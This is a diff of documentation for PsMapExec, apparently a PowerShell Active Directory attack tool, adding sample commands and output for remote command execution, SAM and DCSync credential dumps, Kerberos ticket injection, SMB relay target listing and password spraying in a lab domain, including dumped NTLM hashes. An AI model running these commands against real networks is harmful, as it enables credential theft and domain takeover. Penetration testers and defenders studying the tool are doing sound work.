@@ -1,23 +1,24 @@
-# Contents
+## Introduction
 
 ## Contents
 
-| Section | Link |
-|--------|------|
-| Command Execution | [Jump](#command-execution) |
-| DCSync             | [Jump](#dcsync) |
-| Inject             | [Jump](#inject) |
-| GenRelayList / SMB Signing | [Jump](#genrelaylist--smb-signing) |
-| IPMI               | [Jump](#ipmi) |
-| Kerberoast         | [Jump](#kerberoast) |
-| MSSQL              | [Jump](#mssql) |
-| Session Hunter     | [Jump](#session-hunter) |
-| Spray              | [Jump](#spray) |
+### 🔗 Table of Contents
 
+- [Command Execution](#command-execution)  
+- [DCSync](#dcsync)  
+- [Inject](#inject)  
+- [GenRelayList / SMB Signing](#genrelaylist--smb-signing)  
+- [IPMI](#ipmi)  
+- [Kerberoast](#kerberoast)  
+- [MSSQL](#mssql)  
+- [Session Hunter](#session-hunter)  
+- [Spray](#spray)
 
-# Command Execution
+&nbsp;
 
-## Command Execution Methods
+&nbsp;
+
+# Command Execution Methods
 
 The following methods support command execution and running modules on target systems:
 
@@ -44,7 +45,7 @@ PsMapExec [Method] -Targets All -Username [Username] -Hash [NTLM/RC4/AES256]
 # With Ticket
 PsMapExec [Method] -Targets All -Ticket [doI.. OR Path to ticket file]
 
-# Local Authentication (WMI and MSSQL only) (Password Auth only)
+# Local Authentication (WMI and MSSQL only) (Password auth only)
 PsMapExec WMI -Targets All -Username Administrator -Password Password -LocalAuth
 ```
 
@@ -55,6 +56,15 @@ All currently supported command execution methods support the `-Command`  parame
 ```powershell
 PsMapExec [Method] -Targets All -Command "whoami"
 ```
+```
+PS > PsMapExec wmi -Targets All -Command "whoami"
+
+WMI   10.10.10.5      SRV2012.security.local        Windows Server 2012 R2 Standard   [+] SUCCESS
+security\moe
+
+WMI   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
+security\moe
+```
 
 ### Module Execution
 
@@ -63,9 +73,16 @@ All currently supported command execution methods support the `-Module`  paramet
 ```powershell
 # Syntax example
 PsMapExec [Method] -Targets All -Module [Module]
+```
+```
+PS C:\Users\moe> PsMapExec smb -Targets "MSSQL*" -Module sam -ShowOutput
 
-# Command Example
-PsMapExec WMI -Targets All -Module LogonPasswords
+SMB   10.10.10.17     MSSQL01.security.local        Windows Server 2022 Standard      [+] SUCCESS
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+MSSQL_Admin:1000:aad3b435b51404eeaad3b435b51404ee:9bff06fe611486579fb74037890fda96:::
+
+SMB   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
 ```
 
 &nbsp;
@@ -74,21 +91,65 @@ PsMapExec WMI -Targets All -Module LogonPasswords
 
 # DCSync
 
-Performs DCSync against specified domain controllers. Output for each system is stored in `$pwd\PME\DCSync\DCSync_Full_Dump` unless a specific user is targeted in which case data is stored in `$pwd\PME\DCSync\DCSync_User_Dump`
+Performs DCSync against specified Domain Controller(s). Output is stored in `$pwd\PME\DCSync\DCSync_Full_Dump` unless a specific user is targeted in which case data is stored in `$pwd\PME\DCSync\DCSync_User_Dump`
 
 ```powershell
 # Target a specific DC
 PsMapExec dcsync -Targets DC01.security.local -ShowOutput
 
-# Target all DCs (Syncs all accounts, noisy)
-PsMapExec dcsync -Targets DC -ShowOutput
+# Target all DCs (Syncs all accounts, on all DCs)(Should probably disallow this)
+PsMapExec dcsync -Targets DCs -ShowOutput
+```
+
+### Example Output 
+```
+PS > PsMapExec dcsync -Targets DC01.security.local -ShowOutput
+
+DCSync   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+SECURITY-CA$::aad3b435b51404eeaad3b435b51404ee:6e0028f4965e20e922fde677e40f9831:::
+krbtgt::aad3b435b51404eeaad3b435b51404ee:bca1f3ee9cb3b27da08a2d754fffff7d:::
+WS-APPLOCKER$::aad3b435b51404eeaad3b435b51404ee:8d827964afd7526ebd1c9fddbd85f899:::
+MSSQL02$::aad3b435b51404eeaad3b435b51404ee:b58cff1e40f33c061af24cd485a07f33:::
+WS07$::aad3b435b51404eeaad3b435b51404ee:7ed1fcc31ab5610452604c4644b3c7e0:::
+SRV2012$::aad3b435b51404eeaad3b435b51404ee:d167e284b82d44414b3eb49cab3c98db:::
+Administrator::aad3b435b51404eeaad3b435b51404ee:602f5c34346bc946f9ac2c0922cd9ef6:::
+
+Parsing Results
+
+[*] Parsed NTDS files stored in C:\Users\moe\PME\DCSync\DCSync_Full_Dump
 ```
 
 It is also possible to only sync a single user. It is highly recommended to ensure when doing so, to append the domain netbios name to the username.
 
 
 ```powershell
-PsMapExec dcsync -Targets DC01 -option "dcsync:security\krbtgt" -ShowOutput
+PsMapExec dcsync -Targets DC01.security.local -option "dcsync:security\krbtgt" -ShowOutput
+```
+### Example Output (Single User)
+```
+PS > PsMapExec dcsync -Targets DC01.security.local -option "dcsync:security\krbtgt" -ShowOutput
+
+DCSync   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+< -- Snip -->
+
+** SAM ACCOUNT **
+
+SAM Username         : krbtgt
+Account Type         : 30000000 ( USER_OBJECT )
+User Account Control : 00000202 ( ACCOUNTDISABLE NORMAL_ACCOUNT )
+Account expiration   : 
+Password last change : 17/05/2025 11:36:26
+Object Security ID   : S-1-5-21-1201573619-2117991115-2379797238-502
+Object Relative ID   : 502
+
+Credentials:
+  Hash NtLm: bca1f3ee9cb3b27da08a2d754fffff7d
+    ntlm- 0: bca1f3ee9cb3b27da08a2d754fffff7d
+    lm  - 0: 327d0b3e9bd74fc308bef6164bd10393
+
+< -- Snip -->
 ```
 
 
@@ -136,6 +197,44 @@ Traditional username and password combination is also supported.
 PsMapExec Inject -Username [User] -Password [Password] -Domain [Domain]
 ```
 
+### Example Output
+```
+PS > klist
+
+Current LogonId is 0:0xb7ed6
+
+#0>	Client: Moe @ SECURITY.LOCAL
+	Server: krbtgt/SECURITY.LOCAL @ SECURITY.LOCAL
+	KerbTicket Encryption Type: AES-256-CTS-HMAC-SHA1-96
+	Ticket Flags 0x40e10000 -> forwardable renewable initial pre_authent name_canonicalize 
+	Start Time: 5/23/2025 8:20:30 (local)
+	End Time:   5/23/2025 18:20:30 (local)
+	Renew Time: 5/30/2025 8:20:30 (local)
+	Session Key Type: AES-256-CTS-HMAC-SHA1-96
+	Cache Flags: 0x1 -> PRIMARY 
+	Kdc Called: 
+
+
+PS C:\Users\moe> PsMapExec inject -Username administrator -Password Password123!!
+
+[+] Ticket Successfuly Injected
+
+PS > klist
+
+Current LogonId is 0:0xb7ed6
+
+#0>	Client: Administrator @ SECURITY.LOCAL
+	Server: krbtgt/SECURITY.LOCAL @ SECURITY.LOCAL
+	KerbTicket Encryption Type: AES-256-CTS-HMAC-SHA1-96
+	Ticket Flags 0x40e10000 -> forwardable renewable initial pre_authent name_canonicalize 
+	Start Time: 5/23/2025 8:21:08 (local)
+	End Time:   5/23/2025 18:21:08 (local)
+	Renew Time: 5/30/2025 8:21:08 (local)
+	Session Key Type: AES-256-CTS-HMAC-SHA1-96
+	Cache Flags: 0x1 -> PRIMARY 
+	Kdc Called: 
+```
+
 
 
 &nbsp;
@@ -145,7 +244,7 @@ PsMapExec Inject -Username [User] -Password [Password] -Domain [Domain]
 
 # GenRelayList / SMB Signing
 
-PsMapExec supports SMB signing checks to determine which specified targets have signing enabled
+PsMapExec supports SMB signing checks to determine which specified targets have signing enabled.
 
 Output for systems which do not require SMB signing will be stored in `$pwd\PME\SMB\SigningNotRequired.txt`
 
@@ -165,6 +264,21 @@ PsMapExec GenRelayList -Targets All
 
 By default, the results are parsed and a list of hostnames are written to disk in the PME folder for all hosts which do not require signing.
 
+### Example Output
+```
+PS > PsMapExec GenRelayList -Targets All -Domain Security.local
+
+GenRelayList   10.10.10.111    DC02.security.local           Windows Server 2019 Standard      [-] SMB Signing Required
+GenRelayList   10.10.10.100    DC01.security.local           Windows Server 2022 Standard      [-] SMB Signing Required
+GenRelayList   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [+] SMB Signing not Required
+GenRelayList   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SMB Signing not Required
+GenRelayList   10.10.10.5      SRV2012.security.local        Windows Server 2012 R2 Standard   [+] SMB Signing not Required
+GenRelayList   10.10.10.17     MSSQL01.security.local        Windows Server 2022 Standard      [-] SMB Signing Required
+
+Success Count    : 3
+Script Completed : 08:18:34
+Elapsed Time     : 00:00:01.2651776
+```
 
 &nbsp;
 
@@ -172,7 +286,7 @@ By default, the results are parsed and a list of hostnames are written to disk i
 
 # IPMI
 
-IPMI is now supported. This method will attempt to dump hashes to vulnerable IPMI servers. By default, a built in user list is used unless specified in which case a user list can be queried from the domain
+This method will attempt to dump hashes for vulnerable IPMI servers. By default, a built in user list is used unless otherwise specified in which case a user list can be queried from the domain or a single username can be tried against the IPMI server.
 
 Successful hash output is written to `$PWD\PME\IPMI`
 
@@ -326,28 +440,31 @@ PsMapExec SessionHunter -Targets [Targets] -Module [Module]
 
 # Spray
 
-The spray module provides different password spraying techniques. PsMapExec takes into account the default domain policy's account lockout threshold to prevent user account lockouts. However, it does not consider fine-grained password policies. It's advisable to assess whether such policies are in place within the environment to avoid potentially locking out a significant number of user accounts.
+The spray module offers various credential spraying techniques. PsMapExec is designed to respect the domain's default account lockout threshold, helping to prevent user lockouts. However, it does **not** account for fine-grained password policies (FGPPs). It’s recommended to verify whether FGPPs are in use within the environment, as they could lead to unintended account lockouts during spraying.
 
 
 ## Usage
 
 ### Targets
-When using the Spray method, the `-Targets` parameter is used to specify which accounts to perform password spraying on. Specifying "all" we spray all enabled user accounts in the domain. Otherwise, any other value will be treated as a group name. When `-Targets` is omitted, PsMapExec will spray all enabled active directory accounts.
+When using the Spray method, the `-Targets` parameter is used to specify which accounts to perform password spraying on. if `-Targets` is not specified all enabled user accounts for the targeted or current domain will be sprayed against. 
+
+Other values for `-Targets` are supported; as shown below:
 
 ```powershell
-PsMapExec Spray -Targets all              # Sprays all users
-PsMapExec Spray -Targets "C:\Users.txt"   # Sprays users from list (SamAccountNames)
-PsMapExec Spray -Targets "AdminCount=1"   # Sprays targets with AdminCount=1
-PsMapExec Spray -Targets "Group Name"     # Sprays members of group
+PsMapExec Spray -Domain Security.local                           # Sprays all users
+PsMapExec Spray -Domain Security.local -Targets "All"            # Sprays all users
+PsMapExec Spray -Domain Security.local -Targets "C:\Users.txt"   # Sprays users from list (SamAccountNames)
+PsMapExec Spray -Domain Security.local -Targets "AdminCount=1"   # Sprays targets which have the attribute AdminCount=1
+PsMapExec Spray -Domain Security.local -Targets "Group Name"     # Sprays members of group
 ```
 
 ### Hash
-Hash authentication supports RC4/NT, NTLM and AES256 hashes
+Hash authentication supports NT, LM:NT and AES256 hashes
 
 ```powershell
 PsMapExec Spray -SprayHash [RC4]
 PsMapExec Spray -SprayHash [AES256]
-PsMapExec Spray -SprayHash [NTLM]
+PsMapExec Spray -SprayHash [LM:NT]
 ```
 
 ### Password
@@ -356,7 +473,7 @@ PsMapExec Spray -SprayHash [NTLM]
 PsMapExec Spray -SprayPassword [Password]
 ```
 
-### AccountAsPasswords
+### AccountAsPassword
 
 Sets the password to the username value.
 
@@ -382,16 +499,41 @@ PsMapExec Spray -Pre2k
 
 ### SuccessOnly
 
-Displays only successful authentication attempts.
+Displays only successful authentication attempts. This is recommended in large domains as a large number of console writes hinders the speed PowerShell significantly.
 
 ```powershell
 PsMapExec Spray -SprayPassword [Password] -SuccessOnly
 ```
 
-## Output
-bla bla
+### Example Output
 
-- Cross Domain Authentication spraying
-- Optional params such as -Success and -Domain
-- Anything else?
-- Spraying AES128 and AES256 is redundent as the keys are unique as I think its based on username being a salt in the key?
+```
+PS > pme spray -domain security.local -SprayPassword Password123
+
+ - Lockout Threshold  : 20
+ - Safety Limit value : 18
+ - Removed disabled accounts from spraying
+
+[*] Spraying with password value: Password123
+
+[-] security.local\Administrator
+[+] security.local\Moe
+[+] security.local\mendez
+[+] security.local\yap-yap
+[+] security.local\arbiter
+[-] security.local\Foehammer
+[-] security.local\NobleSix
+[+] security.local\Protected
+
+
+[*] Valid credential pairs 
+ 
+[+] security.local\Moe
+[+] security.local\mendez
+[+] security.local\yap-yap
+[+] security.local\arbiter
+[+] security.local\Protected
+
+[*] Output written to C:\Users\moe\PME\Spraying
+```
+
